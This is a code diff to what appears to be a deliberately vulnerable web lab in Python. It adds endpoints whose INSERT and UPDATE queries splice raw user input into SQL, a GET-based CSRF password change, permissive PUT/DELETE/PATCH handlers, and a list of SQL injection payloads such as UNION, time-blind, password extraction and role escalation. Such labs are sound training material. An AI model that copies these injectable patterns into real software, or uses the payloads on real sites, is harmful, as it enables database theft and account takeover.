@@ -102,6 +102,9 @@ pre{background:#0d1117;padding:15px;border-radius:6px;border:1px solid #30363d;o
 
 def query_db(sql, one=False):
     sql = sql.replace('/**/', ' ').replace('&&', ' AND ').replace('||', ' OR ')
+    # Handle # comment (SQLite uses --, simulate # as comment)
+    if '#' in sql:
+        sql = sql[:sql.index('#')]
     statements = [s.strip() for s in sql.split(';') if s.strip()]
     if len(statements) > 1:
         rows = None
@@ -229,27 +232,55 @@ class Handler(BaseHTTPRequestHandler):
 <div class="level"><b>K:</b> admin' AND (SELECT 'a' FROM users LIMIT 1)='a'--</div>
 <div class="level"><b>L:</b> ' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL--</div>
 <div class="level"><b>M:</b> admin' ORDER BY 1--</div>
-<div class="level"><b>N:</b> ' GROUP BY id HAVING 1=1--</div>
-<div class="level"><b>O:</b> admin','hacked','admin','x','y')--</div>
-<div class="level"><b>P:</b> x', role='admin' WHERE id=1--</div>
+<div class="level"><b>N:</b> admin' GROUP BY id HAVING 1=1--</div>
+<div class="level"><b>O:</b> INSERT: /register → admin','hacked','admin','x','y')--</div>
+<div class="level"><b>P:</b> UPDATE: /changepw → x', role='admin' WHERE id=1--</div>
 <div class="level"><b>Q:</b> admin' AND 1=CAST((SELECT password FROM users LIMIT 1) AS INT)--</div>
-<div class="level"><b>R:</b> Register: admin'-- then login</div>
+<div class="level"><b>R:</b> Second-order: Register admin'-- at /register then login</div>
 <div class="level"><b>S:</b> Time blind: admin' AND (SELECT randomblob(500000000))--</div>
 <div class="level"><b>T:</b> Bool extract: admin' AND SUBSTRING(password,1,1)='a'--</div>
-<div class="level"><b>U:</b> Comment var: admin'/# bypass</div>
+<div class="level"><b>U:</b> Comment var: admin'/**/OR/**/1=1-- (SQL comment)</div>
 <div class="level"><b>V:</b> OR bypass: admin'/**/OR/**/'1'='1</div>
 <div class="level"><b>W:</b> IN clause: admin' AND 1 IN (SELECT 1)--</div>
 <div class="level"><b>X:</b> EXISTS: admin' AND (SELECT 1 FROM users WHERE 1=1)--</div>
 <div class="level"><b>Y:</b> BETWEEN: admin' AND 1 BETWEEN 0 AND 2--</div>
 <div class="level"><b>Z:</b> NOT: admin' AND NOT 1=2--</div>
 <div class="level"><b>AA:</b> CHAR: admin' AND CHAR(65)=CHAR(65)--</div>
-<div class="level"><b>BB:</b> REGEXP: admin' AND username REGEXP '^a'--</div>
+<div class="level"><b>BB:</b> LIKE: admin' AND username LIKE 'a%'--</div>
 <div class="level"><b>CC:</b> Multi stacked: admin';SELECT 1;SELECT 2--</div>
 <div class="level"><b>DD:</b> Multi-line: admin'%0aOR%0a1=1--</div>
 <div class="level"><b>EE:</b> Width bypass: admin'/**/ /**/OR/**/ /**/1=1--</div>
 <div class="level"><b>FF:</b> LPAD: admin' AND LPAD('a',1,'a')='a'--</div>
 <div class="level"><b>GG:</b> WHERE rewrite: 1' AND 1=1 OR username='admin'--</div>
 </div></body></html>""")
+            return
+
+        # =================================================================
+        # SQLi Registration & Password Change (for INSERT/UPDATE inject)
+        # =================================================================
+        if path == "/register":
+            self.resp(200, f"""<!DOCTYPE html><html><head>{CSS}</head><body>
+<h1>Registration (for SQLi INSERT inject)</h1><div class="nav"><a href="/login">Back to SQLi</a></div>
+<form method="POST" action="/register">
+<div><label>Username:</label><br><input type="text" name="username" style="width:300px"></div>
+<div><label>Password:</label><br><input type="password" name="password" style="width:300px"></div>
+<div><button type="submit">Register</button></div></form>
+<div class="card"><h3>SQLi Types:</h3>
+<div class="level"><b>O - INSERT inject:</b> admin','hacked','admin','x','y')--</div>
+<div class="level"><b>P - UPDATE inject:</b> (use /changepw instead)</div>
+<div class="level"><b>R - Second-order:</b> Register admin'-- then login</div></div></body></html>""")
+            return
+
+        if path == "/changepw":
+            self.resp(200, f"""<!DOCTYPE html><html><head>{CSS}</head><body>
+<h1>Change Password (for SQLi UPDATE inject)</h1><div class="nav"><a href="/login">Back to SQLi</a></div>
+<form method="POST" action="/changepw">
+<div><label>Username:</label><br><input type="text" name="username" style="width:300px"></div>
+<div><label>Current Password:</label><br><input type="password" name="password" style="width:300px"></div>
+<div><label>New Password:</label><br><input type="text" name="new_password" style="width:300px"></div>
+<div><button type="submit">Change</button></div></form>
+<div class="card"><h3>SQLi Type:</h3>
+<div class="level"><b>P - UPDATE inject:</b> x', role='admin' WHERE id=1--</div></div></body></html>""")
             return
 
         # =================================================================
@@ -599,6 +630,15 @@ navigator.sendBeacon('http://localhost:8888/csrf_change','new_password=BEACON_HA
 document.getElementById('r').innerHTML='Sent via sendBeacon! Password changed to BEACON_HACKED';
 </script>
 <a href="/">Back</a></body></html>""")
+            return
+
+        # CSRF GET handler
+        if path == "/csrf_change":
+            pw = q.get("new_password", [""])[0]
+            self.resp(200, f"""<!DOCTYPE html><html><head>{CSS}</head><body>
+<h1>CSRF Attack Successful!</h1>
+<div class="card"><p style="color:#ff6b6b">New password: <b>{pw}</b> - Changed via GET!</p></div>
+<p><a href="/csrf">Back</a> | <a href="/">Home</a></p></body></html>""")
             return
 
         # =================================================================
@@ -1284,6 +1324,42 @@ function send(){{ws.send(document.getElementById('msg').value);document.getEleme
         self.resp(404, "<h1>404</h1><p><a href='/'>Home</a></p>")
 
     # =====================================================================
+    # PUT/DELETE/PATCH/OPTIONS HANDLERS
+    # =====================================================================
+    def do_PUT(self):
+        length = int(self.headers.get("Content-Length", 0))
+        body = self.rfile.read(length).decode("utf-8", errors="replace") if length else ""
+        self.resp(200, f"""<!DOCTYPE html><html><head>{CSS}</head><body>
+<h1>23. Verb Tampering</h1><div class="nav"><a href="/">Back</a></div>
+<div class="card"><h3>Method: PUT</h3><pre>PUT received! Data updated.
+Body: {body}</pre></div>
+<div class="card"><h3>Protection:</h3><pre>Allow: GET, POST only</pre></div>
+<p><a href="/verb">Try other methods</a></p></body></html>""")
+
+    def do_DELETE(self):
+        self.resp(200, f"""<!DOCTYPE html><html><head>{CSS}</head><body>
+<h1>23. Verb Tampering</h1><div class="nav"><a href="/">Back</a></div>
+<div class="card"><h3>Method: DELETE</h3><pre>DELETE received! Resource deleted.
+VULNERABLE: DELETE should be blocked!</pre></div>
+<p><a href="/verb">Try other methods</a></p></body></html>""")
+
+    def do_PATCH(self):
+        length = int(self.headers.get("Content-Length", 0))
+        body = self.rfile.read(length).decode("utf-8", errors="replace") if length else ""
+        self.resp(200, f"""<!DOCTYPE html><html><head>{CSS}</head><body>
+<h1>23. Verb Tampering</h1><div class="nav"><a href="/">Back</a></div>
+<div class="card"><h3>Method: PATCH</h3><pre>PATCH received! Resource modified.
+Body: {body}</pre></div>
+<p><a href="/verb">Try other methods</a></p></body></html>""")
+
+    def do_OPTIONS(self):
+        self.send_response(200)
+        self.send_header("Allow", "GET, POST, PUT, DELETE, PATCH, OPTIONS, TRACE")
+        self.send_header("Content-Type", "text/plain")
+        self.end_headers()
+        self.wfile.write(b"Allowed: GET, POST, PUT, DELETE, PATCH, OPTIONS, TRACE")
+
+    # =====================================================================
     # POST HANDLERS
     # =====================================================================
     def do_POST(self):
@@ -1365,6 +1441,53 @@ function send(){{ws.send(document.getElementById('msg').value);document.getEleme
 <p><a href="/upload">Upload more</a> | <a href="/">Home</a></p></body></html>""")
                         return
             self.resp(200, "<p>No file selected</p><p><a href='/upload'>Back</a></p>")
+            return
+
+        # ========== SQLi Registration (for INSERT/UPDATE inject) ==========
+        if path == "/register":
+            user = unquote(unquote(params.get("username", [""])[0]))
+            pw = unquote(unquote(params.get("password", [""])[0]))
+            sql = f"INSERT INTO users (username, password, role, secret, email) VALUES ('{user}', '{pw}', 'user', 'no_secret', '{user}@vulnlab.com')"
+            rows = query_db(sql)
+            if isinstance(rows, str):
+                result_display = f"SQL Error: {rows}"
+                color = "#ff6b6b"
+            else:
+                result_display = f"User '{user}' registered!"
+                color = "#4ecdc4"
+            self.resp(200, f"""<!DOCTYPE html><html><head>{CSS}</head><body>
+<h1>Registration (for SQLi INSERT/UPDATE)</h1><div class="nav"><a href="/login">Back to SQLi</a></div>
+<form method="POST" action="/register">
+<div><label>Username:</label><br><input type="text" name="username" style="width:300px"></div>
+<div><label>Password:</label><br><input type="password" name="password" style="width:300px"></div>
+<div><button type="submit">Register</button></div></form>
+<div class="card"><h3>SQL Query:</h3><pre>{sql}</pre></div>
+<div class="card"><h3>Result:</h3><p style="color:{color}">{result_display}</p></div>
+<p><a href="/register">Register again</a></p></body></html>""")
+            return
+
+        if path == "/changepw":
+            user = unquote(unquote(params.get("username", [""])[0]))
+            pw = unquote(unquote(params.get("password", [""])[0]))
+            newpw = unquote(unquote(params.get("new_password", [""])[0]))
+            sql = f"UPDATE users SET password='{newpw}' WHERE username='{user}' AND password='{pw}'"
+            rows = query_db(sql)
+            if isinstance(rows, str):
+                result_display = f"SQL Error: {rows}"
+                color = "#ff6b6b"
+            else:
+                result_display = f"Password updated for '{user}'!"
+                color = "#4ecdc4"
+            self.resp(200, f"""<!DOCTYPE html><html><head>{CSS}</head><body>
+<h1>Change Password (for SQLi UPDATE)</h1><div class="nav"><a href="/login">Back to SQLi</a></div>
+<form method="POST" action="/changepw">
+<div><label>Username:</label><br><input type="text" name="username" style="width:300px"></div>
+<div><label>Current Password:</label><br><input type="password" name="password" style="width:300px"></div>
+<div><label>New Password:</label><br><input type="text" name="new_password" style="width:300px"></div>
+<div><button type="submit">Change</button></div></form>
+<div class="card"><h3>SQL Query:</h3><pre>{sql}</pre></div>
+<div class="card"><h3>Result:</h3><p style="color:{color}">{result_display}</p></div>
+<p><a href="/changepw">Change again</a></p></body></html>""")
             return
 
         # ========== 8. CSRF ==========
